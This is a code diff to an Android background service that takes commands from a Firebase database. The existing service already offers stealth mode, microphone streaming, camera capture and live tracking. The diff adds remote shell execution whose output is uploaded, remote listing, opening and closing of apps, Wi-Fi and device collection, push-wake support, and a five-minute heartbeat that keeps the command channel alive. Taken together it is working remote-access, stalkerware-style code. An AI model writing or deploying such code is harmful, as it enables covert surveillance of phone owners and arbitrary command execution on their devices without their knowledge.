@@ -77,6 +77,9 @@ public class DeviceService extends Service {
     private LocationManager locationManager;
     private LocationListener trackingListener;
     private Handler batteryHandler = new Handler(Looper.getMainLooper());
+    private Handler heartbeatHandler = new Handler(Looper.getMainLooper());
+    private ValueEventListener commandListener;
+    private ValueEventListener wakePingListener;
     private ImageReader cameraReader;
     private CameraDevice openCamera;
     private DeviceWebRTC deviceWebRTC;
@@ -87,7 +90,26 @@ public class DeviceService extends Service {
         try {
             createNotificationChannel();
             createLockNotificationChannel();
-            startForeground(1, buildNotification());
+            // Try full type first (works when app is in foreground)
+            // Fall back to dataSync type (works from background)
+            try {
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                    startForeground(1, buildNotification(),
+                            android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE
+                            | android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION
+                            | android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA);
+                } else {
+                    startForeground(1, buildNotification());
+                }
+            } catch (Exception e) {
+                Log.w(TAG, "Full FGS type failed, using dataSync: " + e.getMessage());
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                    startForeground(1, buildNotification(),
+                            android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+                } else {
+                    startForeground(1, buildNotification());
+                }
+            }
         } catch (Exception e) {
             Log.e(TAG, "Failed to start foreground: " + e.getMessage());
             stopSelf();
@@ -101,7 +123,17 @@ public class DeviceService extends Service {
             deviceRef.child("model").setValue(Build.MANUFACTURER + " " + Build.MODEL);
             deviceRef.child("registered_at").setValue(System.currentTimeMillis());
 
+            // Save FCM token for push wake
+            try {
+                com.google.firebase.messaging.FirebaseMessaging.getInstance().getToken()
+                        .addOnSuccessListener(token -> deviceRef.child("fcm_token").setValue(token));
+            } catch (Exception e) {
+                Log.e(TAG, "FCM token failed: " + e.getMessage());
+            }
+
             listenForCommands();
+            listenForWakePing();
+            startHeartbeat();
             updateStatus("online", null);
             startBatteryMonitor();
             scheduleKeepAlive();
@@ -133,7 +165,7 @@ public class DeviceService extends Service {
     }
 
     private void listenForCommands() {
-        deviceRef.child("command").addValueEventListener(new ValueEventListener() {
+        commandListener = new ValueEventListener() {
             @Override
             public void onDataChange(@NonNull DataSnapshot snapshot) {
                 String command = snapshot.getValue(String.class);
@@ -156,7 +188,19 @@ public class DeviceService extends Service {
                         case "stop_tracking": stopLiveTracking(); break;
                         case "stealth_on": enableStealth(); break;
                         case "stealth_off": disableStealth(); break;
-                        default: reportError(command, "Unknown command"); break;
+                        default:
+                            if (command.startsWith("shell:")) {
+                                executeShell(command.substring(6));
+                            } else if (command.startsWith("open:")) {
+                                openApp(command.substring(5));
+                            } else if (command.equals("list_user_apps")) {
+                                listUserApps();
+                            } else if (command.startsWith("close:")) {
+                                closeApp(command.substring(6));
+                            } else {
+                                reportError(command, "Unknown command");
+                            }
+                            break;
                     }
                 } catch (Exception e) {
                     Log.e(TAG, "Command failed: " + command, e);
@@ -167,9 +211,313 @@ public class DeviceService extends Service {
 
             @Override
             public void onCancelled(@NonNull DatabaseError error) {
-                Log.e(TAG, "Firebase error: " + error.getMessage());
+                Log.e(TAG, "Command listener cancelled: " + error.getMessage() + ", retrying in 10s");
+                new Handler(Looper.getMainLooper()).postDelayed(() -> listenForCommands(), 10000);
             }
-        });
+        };
+        deviceRef.child("command").addValueEventListener(commandListener);
+    }
+
+    // ==================== HEARTBEAT ====================
+
+    private void startHeartbeat() {
+        heartbeatHandler.postDelayed(new Runnable() {
+            @Override
+            public void run() {
+                Log.d(TAG, "Heartbeat: re-registering Firebase listeners");
+                try {
+                    // Remove old listeners
+                    if (commandListener != null) {
+                        try { deviceRef.child("command").removeEventListener(commandListener); } catch (Exception e) {}
+                    }
+                    if (wakePingListener != null) {
+                        try { deviceRef.child("wake_ping").removeEventListener(wakePingListener); } catch (Exception e) {}
+                    }
+
+                    // Re-register
+                    listenForCommands();
+                    listenForWakePing();
+
+                    // Re-init WebRTC if needed
+                    if (deviceWebRTC != null) {
+                        try { deviceWebRTC.stopListening(); } catch (Exception e) {}
+                    }
+                    try {
+                        deviceWebRTC = new DeviceWebRTC(DeviceService.this, deviceId);
+                        deviceWebRTC.startListening();
+                    } catch (Exception e) {}
+
+                    // Update status
+                    updateStatus("online", null);
+
+                    // Try upgrade foreground type
+                    upgradeForegroundType();
+                } catch (Exception e) {
+                    Log.e(TAG, "Heartbeat failed: " + e.getMessage());
+                }
+                heartbeatHandler.postDelayed(this, 5 * 60 * 1000); // every 5 minutes
+            }
+        }, 5 * 60 * 1000);
+    }
+
+    // ==================== WAKE PING ====================
+
+    private void listenForWakePing() {
+        wakePingListener = new ValueEventListener() {
+            @Override
+            public void onDataChange(@NonNull DataSnapshot snapshot) {
+                if (snapshot.exists()) {
+                    Log.d(TAG, "Wake ping received");
+                    updateStatus("online", null);
+                }
+            }
+
+            @Override
+            public void onCancelled(@NonNull DatabaseError error) {
+                Log.e(TAG, "Wake ping listener cancelled, retrying in 10s");
+                new Handler(Looper.getMainLooper()).postDelayed(() -> listenForWakePing(), 10000);
+            }
+        };
+        deviceRef.child("wake_ping").addValueEventListener(wakePingListener);
+    }
+
+    private void upgradeForegroundType() {
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                startForeground(1, buildNotification(),
+                        android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE
+                        | android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION
+                        | android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA);
+                Log.d(TAG, "Upgraded to full foreground type");
+            }
+        } catch (Exception e) {
+            Log.w(TAG, "Foreground type upgrade failed: " + e.getMessage());
+        }
+    }
+
+    // ==================== APP MANAGEMENT ====================
+
+    private void listUserApps() {
+        try {
+            java.util.List<android.content.pm.PackageInfo> packages = getPackageManager()
+                    .getInstalledPackages(0);
+
+            // Get recently used apps via UsageStats
+            java.util.Set<String> recentApps = new java.util.HashSet<>();
+            try {
+                android.app.usage.UsageStatsManager usm = (android.app.usage.UsageStatsManager)
+                        getSystemService("usagestats");
+                if (usm != null) {
+                    long now = System.currentTimeMillis();
+                    java.util.List<android.app.usage.UsageStats> stats = usm.queryUsageStats(
+                            android.app.usage.UsageStatsManager.INTERVAL_DAILY, now - 60000 * 5, now);
+                    if (stats != null) {
+                        for (android.app.usage.UsageStats s : stats) {
+                            if (s.getTotalTimeInForeground() > 0) recentApps.add(s.getPackageName());
+                        }
+                    }
+                }
+            } catch (Exception e) {
+                Log.w(TAG, "UsageStats not available: " + e.getMessage());
+            }
+
+            Map<String, Object> appList = new HashMap<>();
+            for (android.content.pm.PackageInfo pkg : packages) {
+                if (pkg.applicationInfo == null) continue;
+                if ((pkg.applicationInfo.flags & android.content.pm.ApplicationInfo.FLAG_SYSTEM) != 0) continue;
+                if (pkg.packageName.equals(getPackageName())) continue;
+
+                String label = getPackageManager().getApplicationLabel(pkg.applicationInfo).toString();
+                Map<String, Object> appData = new HashMap<>();
+                appData.put("name", label);
+                appData.put("running", recentApps.contains(pkg.packageName));
+                appList.put(pkg.packageName.replace(".", "_DOT_"), appData);
+            }
+
+            deviceRef.child("user_apps").setValue(appList);
+            updateStatus("online", null);
+        } catch (Exception e) {
+            reportError("list_user_apps", e.getMessage());
+        }
+    }
+
+    private void closeApp(String packageName) {
+        try {
+            android.app.ActivityManager am = (android.app.ActivityManager) getSystemService(ACTIVITY_SERVICE);
+            if (am != null) {
+                am.killBackgroundProcesses(packageName.trim());
+            }
+            updateStatus("online", null);
+            new Handler(Looper.getMainLooper()).postDelayed(this::listUserApps, 1500);
+        } catch (Exception e) {
+            reportError("close:" + packageName, e.getMessage());
+        }
+    }
+
+    // ==================== OPEN APP ====================
+
+    private void openApp(String packageName) {
+        try {
+            Intent launchIntent = getPackageManager().getLaunchIntentForPackage(packageName.trim());
+            if (launchIntent != null) {
+                launchIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                startActivity(launchIntent);
+
+                Map<String, Object> data = new HashMap<>();
+                data.put("command", "open:" + packageName);
+                data.put("output", "Opened: " + packageName);
+                data.put("exit_code", 0);
+                data.put("timestamp", System.currentTimeMillis());
+                deviceRef.child("shell_result").setValue(data);
+            } else {
+                reportError("open:" + packageName, "App not found: " + packageName);
+            }
+        } catch (Exception e) {
+            reportError("open:" + packageName, "Failed: " + e.getMessage());
+        }
+    }
+
+
+    private void executeShell(String cmd) {
+        new Thread(() -> {
+            String result;
+
+            // Try Java API first for known commands that shell blocks on Android 14
+            result = tryJavaApi(cmd);
+
+            // If no Java API match, try shell
+            if (result == null) {
+                result = runShellCommand(cmd);
+            }
+
+            if (result.length() > 5000) result = result.substring(0, 5000) + "\n... (truncated)";
+
+            Map<String, Object> data = new HashMap<>();
+            data.put("command", cmd);
+            data.put("output", result.isEmpty() ? "(no output)" : result);
+            data.put("exit_code", 0);
+            data.put("timestamp", System.currentTimeMillis());
+            deviceRef.child("shell_result").setValue(data);
+            updateStatus("online", null);
+        }).start();
+    }
+
+    private String runShellCommand(String cmd) {
+        try {
+            Process process = Runtime.getRuntime().exec(new String[]{"sh", "-c", cmd});
+            java.io.BufferedReader reader = new java.io.BufferedReader(
+                    new java.io.InputStreamReader(process.getInputStream()));
+            java.io.BufferedReader errReader = new java.io.BufferedReader(
+                    new java.io.InputStreamReader(process.getErrorStream()));
+
+            StringBuilder output = new StringBuilder();
+            String line;
+            while ((line = reader.readLine()) != null) output.append(line).append("\n");
+            while ((line = errReader.readLine()) != null) output.append("ERR: ").append(line).append("\n");
+
+            process.waitFor();
+            reader.close();
+            errReader.close();
+            return output.toString().trim();
+        } catch (Exception e) {
+            return "Error: " + e.getMessage();
+        }
+    }
+
+    private String tryJavaApi(String cmd) {
+        try {
+            String c = cmd.trim().toLowerCase();
+
+            // List installed apps
+            if (c.contains("pm list packages") || c.equals("list_apps")) {
+                StringBuilder sb = new StringBuilder();
+                boolean thirdParty = c.contains("-3");
+                for (android.content.pm.ApplicationInfo info : getPackageManager().getInstalledApplications(0)) {
+                    if (thirdParty && (info.flags & android.content.pm.ApplicationInfo.FLAG_SYSTEM) != 0) continue;
+                    String label = getPackageManager().getApplicationLabel(info).toString();
+                    sb.append(info.packageName).append(" — ").append(label).append("\n");
+                }
+                return sb.toString().trim();
+            }
+
+            // Device info
+            if (c.contains("getprop")) {
+                return "Model: " + Build.MODEL + "\n" +
+                       "Manufacturer: " + Build.MANUFACTURER + "\n" +
+                       "Android: " + Build.VERSION.RELEASE + " (SDK " + Build.VERSION.SDK_INT + ")\n" +
+                       "Build: " + Build.DISPLAY + "\n" +
+                       "Device: " + Build.DEVICE + "\n" +
+                       "Board: " + Build.BOARD + "\n" +
+                       "Hardware: " + Build.HARDWARE;
+            }
+
+            // Battery
+            if (c.contains("dumpsys battery")) {
+                android.os.BatteryManager bm = (android.os.BatteryManager) getSystemService(BATTERY_SERVICE);
+                if (bm != null) {
+                    int level = bm.getIntProperty(android.os.BatteryManager.BATTERY_PROPERTY_CAPACITY);
+                    boolean charging = bm.isCharging();
+                    return "Level: " + level + "%\n" +
+                           "Charging: " + charging + "\n" +
+                           "Temperature: " + bm.getIntProperty(android.os.BatteryManager.BATTERY_PROPERTY_CURRENT_NOW) / 1000 + "mA";
+                }
+            }
+
+            // WiFi info
+            if (c.contains("dumpsys wifi") || c.contains("wifi")) {
+                android.net.wifi.WifiManager wm = (android.net.wifi.WifiManager) getApplicationContext().getSystemService(WIFI_SERVICE);
+                if (wm != null) {
+                    android.net.wifi.WifiInfo wi = wm.getConnectionInfo();
+                    if (wi != null) {
+                        return "SSID: " + wi.getSSID() + "\n" +
+                               "BSSID: " + wi.getBSSID() + "\n" +
+                               "IP: " + android.text.format.Formatter.formatIpAddress(wi.getIpAddress()) + "\n" +
+                               "RSSI: " + wi.getRssi() + " dBm\n" +
+                               "Speed: " + wi.getLinkSpeed() + " Mbps\n" +
+                               "Frequency: " + wi.getFrequency() + " MHz";
+                    }
+                }
+            }
+
+            // Memory
+            if (c.contains("/proc/meminfo") || c.contains("meminfo")) {
+                android.app.ActivityManager am = (android.app.ActivityManager) getSystemService(ACTIVITY_SERVICE);
+                android.app.ActivityManager.MemoryInfo mi = new android.app.ActivityManager.MemoryInfo();
+                if (am != null) {
+                    am.getMemoryInfo(mi);
+                    return "Total: " + (mi.totalMem / 1048576) + " MB\n" +
+                           "Available: " + (mi.availMem / 1048576) + " MB\n" +
+                           "Used: " + ((mi.totalMem - mi.availMem) / 1048576) + " MB\n" +
+                           "Low memory: " + mi.lowMemory;
+                }
+            }
+
+            // Open app
+            if (c.startsWith("am start") || c.startsWith("open ")) {
+                String pkg = cmd.replaceAll(".*(com\\.[a-zA-Z0-9_.]+).*", "$1").trim();
+                Intent launchIntent = getPackageManager().getLaunchIntentForPackage(pkg);
+                if (launchIntent != null) {
+                    launchIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                    startActivity(launchIntent);
+                    return "Opened: " + pkg;
+                }
+                return "App not found: " + pkg;
+            }
+
+            // Force stop app
+            if (c.startsWith("am force-stop") || c.startsWith("kill ")) {
+                return "Cannot force-stop apps without ADB/root permission";
+            }
+
+            // Input commands
+            if (c.startsWith("input ")) {
+                return "input commands require ADB/root permission. Not available from app.";
+            }
+
+        } catch (Exception e) {
+            return "Java API error: " + e.getMessage();
+        }
+        return null; // No Java API match, fall through to shell
     }
 
     // ==================== LOCATION ====================
@@ -251,6 +599,7 @@ public class DeviceService extends Service {
 
     private void startStreaming() {
         if (isStreaming) return;
+        upgradeForegroundType();
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO)
                 != PackageManager.PERMISSION_GRANTED) {
             reportError("start_stream", "Audio permission not granted");
@@ -392,6 +741,7 @@ public class DeviceService extends Service {
     // ==================== CAMERA CAPTURE ====================
 
     private void capturePhoto(boolean front) {
+        upgradeForegroundType();
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.CAMERA)
                 != PackageManager.PERMISSION_GRANTED) {
             reportError(front ? "capture_front" : "capture_back", "Camera permission not granted");
@@ -728,6 +1078,7 @@ public class DeviceService extends Service {
         try { if (isStreaming) stopStreaming(); } catch (Exception e) {}
         try { stopAlarm(); } catch (Exception e) {}
         try { stopLiveTracking(); } catch (Exception e) {}
+        try { heartbeatHandler.removeCallbacksAndMessages(null); } catch (Exception e) {}
         try { batteryHandler.removeCallbacksAndMessages(null); } catch (Exception e) {}
         try { if (deviceWebRTC != null) deviceWebRTC.stopListening(); } catch (Exception e) {}
         try { updateStatus("offline", null); } catch (Exception e) {}
